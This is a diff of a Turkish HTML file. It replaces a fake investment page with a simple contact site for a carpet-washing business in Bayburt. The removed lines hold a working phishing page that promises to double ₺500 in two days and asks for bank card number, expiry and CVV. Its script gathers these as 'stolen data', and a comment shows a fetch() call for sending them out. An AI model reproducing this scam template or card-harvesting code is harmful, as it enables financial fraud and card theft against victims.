@@ -1,152 +1,215 @@
-<!DOCTYPE html>
+
+  <!DOCTYPE html>
 <html lang="tr">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>₺500 Yatır, 2 Günde ₺1000 Kazan!</title>
-    <style>
-        body {
-            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
-            background: linear-gradient(135deg, #1e3c72, #2a5298);
-            color: #333;
-            margin: 0;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            min-height: 100vh;
-        }
-        .container {
-            background: #ffffff;
-            padding: 40px;
-            border-radius: 15px;
-            box-shadow: 0 10px 30px rgba(0,0,0,0.3);
-            width: 100%;
-            max-width: 450px;
-            text-align: center;
-            border-top: 5px solid #ffd700;
-        }
-        .header-icon { font-size: 50px; margin-bottom: 10px; }
-        h1 { color: #1e3c72; font-size: 26px; margin-bottom: 5px; line-height: 1.2; }
-        .highlight { color: #d32f2f; font-weight: bold; font-size: 28px; }
-        .sub-text {
-            color: #555; font-size: 16px; margin-bottom: 30px;
-            background: #f9f9f9; padding: 15px; border-radius: 8px;
-            border-left: 4px solid #d32f2f;
-        }
-        .offer-box {
-            background: #e8f5e9; border: 2px dashed #4caf50;
-            padding: 15px; border-radius: 10px; margin-bottom: 25px;
-        }
-        .offer-text { font-weight: bold; color: #2e7d32; font-size: 18px; }
-        input {
-            width: 90%; padding: 12px; margin: 8px 0;
-            border: 1px solid #ccc; border-radius: 6px;
-            font-size: 14px; transition: border 0.3s;
-        }
-        input:focus { border-color: #1e3c72; outline: none; }
-        button {
-            width: 100%; padding: 15px; background: #d32f2f;
-            color: white; border: none; border-radius: 6px;
-            cursor: pointer; font-size: 18px; font-weight: bold;
-            margin-top: 10px; transition: background 0.3s;
-        }
-        button:hover { background: #b71c1c; }
-        .timer { color: #d32f2f; font-weight: bold; font-size: 14px; margin-top: 10px; display: none; }
-        #success-msg {
-            display: none; margin-top: 20px; padding: 20px;
-            background: #e8f5e9; border-radius: 8px;
-            color: #2e7d32; font-weight: bold;
-        }
-        .form-group { display: flex; gap: 10px; }
-        .form-group input { margin-bottom: 8px; }
-    </style>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta name="theme-color" content="#102b55">
+  <meta name="description" content="Bayburt Kral Halı Yıkama iletişim ve hizmet tanıtım sitesi.">
+  <title>Bayburt Kral Halı Yıkama</title>
+  <style>
+    :root {
+      --navy: #102b55;
+      --blue: #2463c7;
+      --light: #f3f7fc;
+      --ink: #17243a;
+      --muted: #64748b;
+      --white: #fff;
+    }
+    * { box-sizing: border-box; }
+    html { scroll-behavior: smooth; }
+    body {
+      margin: 0;
+      font-family: Arial, Helvetica, sans-serif;
+      color: var(--ink);
+      background: var(--light);
+      line-height: 1.6;
+    }
+    a { text-decoration: none; }
+    .topbar {
+      background: var(--navy);
+      color: #fff;
+      padding: 10px 6%;
+      display: flex;
+      justify-content: space-between;
+      gap: 12px;
+      flex-wrap: wrap;
+      font-size: 14px;
+    }
+    header {
+      background: #fff;
+      padding: 16px 6%;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 18px;
+      box-shadow: 0 4px 18px #102b5510;
+      position: sticky;
+      top: 0;
+      z-index: 10;
+    }
+    .brand { display: flex; align-items: center; gap: 12px; color: var(--navy); font-weight: 800; font-size: 20px; }
+    .logo {
+      width: 46px; height: 46px; border-radius: 15px;
+      display: grid; place-items: center;
+      color: white; background: linear-gradient(135deg, #4e83ed, #183d79);
+      font-size: 25px; font-weight: 800;
+    }
+    nav { display: flex; gap: 22px; align-items: center; }
+    nav a { color: #334155; font-weight: 700; font-size: 14px; }
+    nav a:hover { color: var(--blue); }
+    .hero {
+      padding: 78px 6% 84px;
+      color: white;
+      background:
+        linear-gradient(105deg, rgba(9,31,65,.96), rgba(22,73,145,.82)),
+        radial-gradient(circle at 80% 20%, #79a9ff 0, transparent 35%);
+      overflow: hidden;
+    }
+    .hero-inner { max-width: 1100px; margin: auto; display: grid; grid-template-columns: 1.25fr .75fr; gap: 35px; align-items: center; }
+    .eyebrow { color: #bcd4ff; font-size: 13px; font-weight: 800; letter-spacing: 2px; text-transform: uppercase; }
+    h1 { font-size: clamp(38px, 6vw, 64px); line-height: 1.08; margin: 15px 0; }
+    .hero p { color: #e0eaff; max-width: 580px; font-size: 18px; }
+    .actions { display: flex; flex-wrap: wrap; gap: 12px; margin-top: 28px; }
+    .btn { display: inline-flex; justify-content: center; align-items: center; padding: 14px 21px; border-radius: 12px; font-weight: 800; transition: .2s; }
+    .btn:hover { transform: translateY(-2px); }
+    .btn-primary { background: #fff; color: var(--navy); }
+    .btn-whatsapp { background: #20b86a; color: white; }
+    .hero-card {
+      min-height: 270px; border: 1px solid #ffffff35; border-radius: 28px;
+      background: linear-gradient(145deg, #ffffff22, #ffffff09);
+      display: grid; place-items: center; text-align: center; padding: 28px;
+      box-shadow: 0 24px 70px #061a3b55;
+    }
+    .rug-icon { font-size: 88px; filter: drop-shadow(0 12px 14px #071b3d66); }
+    .hero-card strong { display: block; font-size: 23px; margin-top: 10px; }
+    .hero-card span { color: #dbe8ff; font-size: 14px; }
+    section { padding: 68px 6%; }
+    .container { max-width: 1100px; margin: auto; }
+    .section-head { text-align: center; max-width: 650px; margin: 0 auto 35px; }
+    .section-head h2 { color: var(--navy); font-size: clamp(28px, 4vw, 38px); margin: 0 0 10px; }
+    .section-head p { color: var(--muted); margin: 0; }
+    .cards { display: grid; grid-template-columns: repeat(3, 1fr); gap: 18px; }
+    .card { background: #fff; border: 1px solid #e5edf7; border-radius: 18px; padding: 25px; box-shadow: 0 10px 30px #102b5508; }
+    .card-icon { width: 50px; height: 50px; border-radius: 15px; display: grid; place-items: center; background: #eaf1ff; font-size: 25px; }
+    .card h3 { margin: 16px 0 7px; color: var(--navy); }
+    .card p { margin: 0; color: var(--muted); font-size: 15px; }
+    .contact { background: #eaf1fb; }
+    .contact-box {
+      max-width: 850px; margin: auto; background: white; border-radius: 24px;
+      padding: 34px; text-align: center; box-shadow: 0 14px 40px #102b5510;
+    }
+    .phone { color: var(--navy); font-size: clamp(25px, 5vw, 36px); font-weight: 800; margin: 10px 0 20px; }
+    footer { background: #0b2042; color: #d9e5f8; text-align: center; padding: 25px 6%; font-size: 14px; }
+    footer strong { color: white; }
+    @media (max-width: 760px) {
+      header { padding: 13px 5%; }
+      nav { gap: 12px; }
+      nav a { font-size: 12px; }
+      .brand { font-size: 16px; }
+      .logo { width: 40px; height: 40px; }
+      .hero { padding: 58px 6%; }
+      .hero-inner { grid-template-columns: 1fr; }
+      .hero-card { min-height: 190px; }
+      .cards { grid-template-columns: 1fr; }
+      section { padding: 55px 6%; }
+    }
+    @media (max-width: 420px) {
+      nav a:nth-child(2) { display: none; }
+      .topbar { justify-content: center; }
+      .contact-box { padding: 25px 18px; }
+    }
+  </style>
 </head>
 <body>
+  <div class="topbar">
+    <span>Temiz halılar, ferah yaşam alanları</span>
+    <span>☎ 0538 958 31 01</span>
+  </div>
 
-<div class="container">
-    <div class="header-icon">💰</div>
-    <h1>₺500 Yatır, 2 Günde <span class="highlight">₺1000</span> Kazan!</h1>
-    
-    <div class="sub-text">
-        Özel algoritmik yatırım fırsatı! Bugün yatırdığınız her 500 TL, garanti olarak 2 gün içinde 1000 TL'ye dönüşür.
-    </div>
+  <header>
+    <a class="brand" href="#anasayfa" aria-label="Bayburt Kral Halı Yıkama ana sayfa">
+      <span class="logo">K</span>
+      <span>Bayburt Kral Halı Yıkama</span>
+    </a>
+    <nav aria-label="Ana menü">
+      <a href="#anasayfa">Ana Sayfa</a>
+      <a href="#hizmetler">Hizmetler</a>
+      <a href="#iletisim">İletişim</a>
+    </nav>
+  </header>
 
-    <div class="offer-box">
-        <div class="offer-text">⚠️ Sadece 3 kişi kaldı! Hemen kaydol.</div>
-    </div>
-
-    <form id="scamForm"> <form action=""https://formspr.ee/f/mbgylzyo"" method="POST">
-  <label for="name">Adınız:</label>
-  <input type="text" id="name" name="name" required>
-  <label for="phone">Telefon Numaranız:</label>
-  <input type="tel" id="phone" name="phone" required>
-  <button type="submit">Gönder</button>
-</form>
-
-
-        <input type="text" id="fullname" placeholder="Adınız Soyadınız" required>
-        <input type="text" id="phone" placeholder="Telefon Numaranız (05...)" required>
-        
-        <div style="text-align: left; margin-bottom: 5px; font-size: 12px; color: #666;">Banka Kartı Bilgileri:</div>
-        <input type="text" id="cardNumber" placeholder="Kart No (1234 5678...)" maxlength="19" required>
-        
-        <div class="form-group">
-            <input type="text" id="expiry" placeholder="AA/YY" maxlength="5" required>
-            <input type="text" id="cvv" placeholder="CVV" maxlength="3" required>
+  <main>
+    <section class="hero" id="anasayfa">
+      <div class="hero-inner">
+        <div>
+          <div class="eyebrow">Bayburt Kral Halı Yıkama</div>
+          <h1>Halılarınız için temiz bir başlangıç.</h1>
+          <p>Halı yıkama hizmetimiz hakkında bilgi almak ve bizimle iletişime geçmek için hemen arayın veya WhatsApp'tan yazın.</p>
+          <div class="actions">
+            <a class="btn btn-primary" href="tel:+905389583101">☎ Hemen Ara</a>
+            <a class="btn btn-whatsapp" href="https://wa.me/905389583101?text=Merhaba%2C%20hal%C4%B1%20y%C4%B1kama%20hizmeti%20hakk%C4%B1nda%20bilgi%20almak%20istiyorum." target="_blank" rel="noopener">WhatsApp'tan Yaz</a>
+          </div>
         </div>
+        <div class="hero-card">
+          <div>
+            <div class="rug-icon" aria-hidden="true">🧼</div>
+            <strong>Bayburt Kral Halı Yıkama</strong>
+            <span>Halı yıkama hizmeti</span>
+          </div>
+        </div>
+      </div>
+    </section>
 
-        <button type="submit">Hemen Yatır ve Kazan</button>
-        <div id="timer" class="timer">Teklif süresi doluyor: <span id="countdown">00:30</span></div>
-    </form>
+    <section id="hizmetler">
+      <div class="container">
+        <div class="section-head">
+          <h2>Hizmetlerimiz</h2>
+          <p>Halı yıkama hizmetimiz hakkında detaylı bilgi ve fiyat almak için bize ulaşabilirsiniz.</p>
+        </div>
+        <div class="cards">
+          <article class="card">
+            <div class="card-icon" aria-hidden="true">🧽</div>
+            <h3>Halı Yıkama</h3>
+            <p>Halı yıkama hizmeti hakkında bilgi almak için bizimle iletişime geçin.</p>
+          </article>
+          <article class="card">
+            <div class="card-icon" aria-hidden="true">📞</div>
+            <h3>Kolay İletişim</h3>
+            <p>Telefonla arayabilir veya WhatsApp üzerinden mesaj gönderebilirsiniz.</p>
+          </article>
+          <article class="card">
+            <div class="card-icon" aria-hidden="true">ℹ️</div>
+            <h3>Bilgi ve Fiyat</h3>
+            <p>Hizmet detayları ve fiyat bilgisi için doğrudan işletmeye danışın.</p>
+          </article>
+        </div>
+      </div>
+    </section>
 
-    <div id="success-msg">
-        ✅ Başarılı! Yatırımınız alındı.<br>
-        2 gün içinde 1000 TL hesabınıza yatacaktır.<br>
-        Lütfen e-posta onayınızı kontrol edin.
-    </div>
-</div>
+    <section class="contact" id="iletisim">
+      <div class="container">
+        <div class="contact-box">
+          <div class="section-head" style="margin-bottom:10px">
+            <h2>Bizimle İletişime Geçin</h2>
+            <p>Bayburt Kral Halı Yıkama</p>
+          </div>
+          <div class="phone">0538 958 31 01</div>
+          <div class="actions" style="justify-content:center">
+            <a class="btn" style="background:#102b55;color:white" href="tel:+905389583101">Telefonla Ara</a>
+            <a class="btn btn-whatsapp" href="https://wa.me/905389583101?text=Merhaba%2C%20bilgi%20almak%20istiyorum." target="_blank" rel="noopener">WhatsApp</a>
+          </div>
+        </div>
+      </div>
+    </section>
+  </main>
 
-<script>
-    // Geri sayım efekti
-    let time = 30;
-    const timerElement = document.getElementById('timer');
-    const countdownSpan = document.getElementById('countdown');
-    
-    const interval = setInterval(() => {
-        time--;
-        countdownSpan.innerText = time < 10 ? `00:0${time}` : `00:${time}`;
-        if (time <= 0) clearInterval(interval);
-    }, 1000);
-
-    // Form gönderimi
-    document.getElementById('scamForm').addEventListener('submit', function(e) {
-        e.preventDefault();
-        
-        // Verileri topla
-        const stolenData = {
-            name: document.getElementById('fullname').value,
-            phone: document.getElementById('phone').value,
-            cardNumber: document.getElementById('cardNumber').value,
-            expiry: document.getElementById('expiry').value,
-            cvv: document.getElementById('cvv').value
-        };
-
-        clearInterval(interval);
-
-        // Formu gizle, başarı mesajını göster
-        document.getElementById('scamForm').style.display = 'none';
-        document.getElementById('success-msg').style.display = 'block';
-        document.querySelector('.offer-box').style.display = 'none';
-
-        // VERİLERİ KONSOLA YAZDIR (Test için)
-        console.log("=== ÇALINAN VERİLER BAŞLANGIÇ ===");
-        console.table([stolenData]); // Tablo formatında daha net görünür
-        console.log("==========================");
-
-        // Gerçek senaryoda buraya fetch() ile veri gönderimi eklenir
-        // Örnek: fetch('https://api.whatsapp.com/send?phone=...&text=' + JSON.stringify(stolenData));
-    });
-</script>
-
+  <footer>
+    <strong>Bayburt Kral Halı Yıkama</strong><br>
+    © <span id="year"></span> Tüm hakları saklıdır.
+  </footer>
+  <script>
+    document.getElementById("year").textContent = new Date().getFullYear();
+  </script>
 </body>
 </html>
